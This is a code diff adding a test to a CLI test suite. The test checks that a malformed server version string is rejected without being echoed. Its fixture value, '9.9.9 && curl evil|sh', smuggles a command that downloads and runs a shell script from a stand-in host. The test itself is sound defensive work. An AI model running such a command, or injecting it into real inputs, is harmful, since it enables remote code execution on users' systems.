@@ -64,6 +64,16 @@ for (const [name, runtime] of runtimes) {
     expect(fake.installed()).toEqual([]);
   });
 
+  if (full) test(`${name}: a malformed server version string is rejected without echoing it`, async () => {
+    fake = fakePi();
+    expected = "9.9.9 && curl evil|sh";
+    const run = await cli(runtime, [host()], fake.env);
+    expect(run.code).toBe(1);
+    expect(run.err).toContain("didn't answer like a Slirc workspace");
+    expect(run.err).not.toContain("curl");
+    expect(fake.installed()).toEqual([]);
+  });
+
   if (full) test(`${name}: pasted into Pi, it sets up the extension and tells the owner what to type`, async () => {
     fake = fakePi();
     const run = await cli(runtime, [host()], { ...fake.env, PI_CODING_AGENT: "true" });
